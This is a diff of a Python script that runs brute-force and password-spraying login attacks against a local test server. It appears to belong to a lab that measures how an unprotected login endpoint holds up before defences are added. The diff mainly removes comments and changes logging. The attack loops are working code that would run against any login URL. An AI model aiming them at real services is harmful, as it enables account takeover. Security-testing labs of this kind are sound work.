@@ -3,11 +3,8 @@ import json
 import itertools
 from collections import defaultdict
 import os
-
-# =======================================================================
-# --- 1. CONFIGURATION (Global Parameters used by multiple functions) ---
-# =======================================================================
-
+import time
+# 1. --- Configuration ---
 SERVER_URL = "http://127.0.0.1:5000"
 LOGIN_ENDPOINT = f"{SERVER_URL}/login"
 DATASET_FILE = "users_dataset.json"
@@ -23,13 +20,12 @@ BRUTE_FORCE_MIN_LENGTH = 6
 BRUTE_FORCE_MAX_LENGTH = 8
 
 # --- Global State ---
-TEST_USERS = {}  # MUST be global/defined outside for all functions to access
+TEST_USERS = {}
 
 
 # --- 2. UTILITY FUNCTIONS ---
 
 def load_users():
-    """Loads the registered users from the dataset file."""
     global TEST_USERS
     try:
         if not os.path.exists(DATASET_FILE):
@@ -45,14 +41,11 @@ def load_users():
 
 
 def attempt_login(username, password):
-    """Sends a login request and returns success status, code, and latency."""
-
     payload = {"username": username, "password": password}
 
     try:
         response = requests.post(LOGIN_ENDPOINT, json=payload, timeout=10)
 
-        # Returns success (bool), status_code (int), latency (dummy 0)
         return response.status_code == 200, response.status_code, 0
 
     except requests.exceptions.ConnectionError:
@@ -77,19 +70,17 @@ def run_targeted_brute_force():
     target_username = list(TEST_USERS.keys())[0]
     bf_attempts_count = 0
 
-    # Loop starts directly at the minimum required length
     for length in range(BRUTE_FORCE_MIN_LENGTH, BRUTE_FORCE_MAX_LENGTH + 1):
         for candidate_tuple in itertools.product(BRUTE_FORCE_CHARSET, repeat=length):
             candidate_password = "".join(candidate_tuple)
 
             bf_attempts_count += 1
 
-            # Attempt login (Sequential call)
+
+
             success, status_code, latency = attempt_login(target_username, candidate_password)
 
-            # Print the current attempt for visibility
-            if bf_attempts_count % 100 == 0 or bf_attempts_count <= 10:
-                print(f"BF: Attempt #{bf_attempts_count}. User: {target_username}, Pass: '{candidate_password}'...")
+            print(f"BF: Attempt #{bf_attempts_count}. User: {target_username}, Pass: '{candidate_password}'...")
 
             if success:
                 print("\n" + "=" * 50)
@@ -104,9 +95,6 @@ def run_targeted_brute_force():
 
 
 def run_password_spraying():
-    """
-    Simulates a SEQUENTIAL Password-Spraying attack, applying filtering and capping.
-    """
     print("\n" + "=" * 50)
     print(f"--- Running SEQUENTIAL PASSWORD SPRAYING Attack (Max attempts: {MAX_TOTAL_ATTEMPTS}) ---")
     print(f"Filtering passwords for length >= {MIN_PASSWORD_LENGTH}...")
@@ -117,48 +105,38 @@ def run_password_spraying():
     passwords_processed = 0
 
     try:
-        # Simple file reading (relying on user assertion that file is correct)
         with open(PASSWORD_SPRAY_FILE, 'r') as f:
             lines = f.readlines()
 
         for line in lines:
-            # STOP condition check
             if attempts_count >= MAX_TOTAL_ATTEMPTS:
                 print(f"\nSTOPPING: Reached maximum limit of {MAX_TOTAL_ATTEMPTS} total attempts.")
                 break
 
-            # String cleaning (only basic strip to remove newlines)
             common_pass = line.strip()
 
             if not common_pass:
                 continue
 
-            # --- CRITICAL FILTER STEP: Length Check ---
             if len(common_pass) < MIN_PASSWORD_LENGTH:
                 continue
-            # ---------------------------
 
-            # If the password passes the filter, count it as one of the passwords used in the attack
             passwords_processed += 1
 
-            # Print the new password being sprayed
             print(f"\nSPRAYING PASS: '{common_pass}' (Total unique passes filtered: {passwords_processed})")
 
-            # Spray this password across ALL users SEQUENTIALLY
             for username, user_data in TEST_USERS.items():
-                if attempts_count >= MAX_TOTAL_ATTEMPTS:  # Secondary stop check
+                if attempts_count >= MAX_TOTAL_ATTEMPTS:
                     break
 
                 if username in cracked_users:
-                    continue  # Skip already cracked accounts
+                    continue
 
                 attempts_count += 1
 
-                # Attempt login (Sequential call)
                 success, status_code, latency = attempt_login(username, common_pass)
 
-                # Detailed attempt log (print every N attempts for visibility)
-                if attempts_count % 500 == 0:
+                if attempts_count % 1000 == 0:
                     print(
                         f"   Checkpoint: Attempt #{attempts_count}. User: {username}...")
 
@@ -172,7 +150,7 @@ def run_password_spraying():
                         f"   !!! CRACKED !!! User: {username} ({user_data['category']}) with password: {common_pass}")
 
             if attempts_count >= MAX_TOTAL_ATTEMPTS:
-                break  # Exit the outer loop if limit reached
+                break
 
     except FileNotFoundError:
         print(f"FATAL: Password list file '{PASSWORD_SPRAY_FILE}' not found. Please ensure it's in the directory.")
@@ -212,10 +190,8 @@ if __name__ == "__main__":
 
     print("\n[--- Starting Baseline Attack Against Zero-Security Server ---]")
 
-    # Run Brute-Force (measures cracking time against one target)
     brute_force_success, bf_attempts = run_targeted_brute_force()
 
-    # Run Password Spraying (measures accounts cracked across all targets)
     spray_cracks, spray_attempts = run_password_spraying()
 
     print("\n--- BASELINE ATTACK SIMULATION COMPLETE ---")
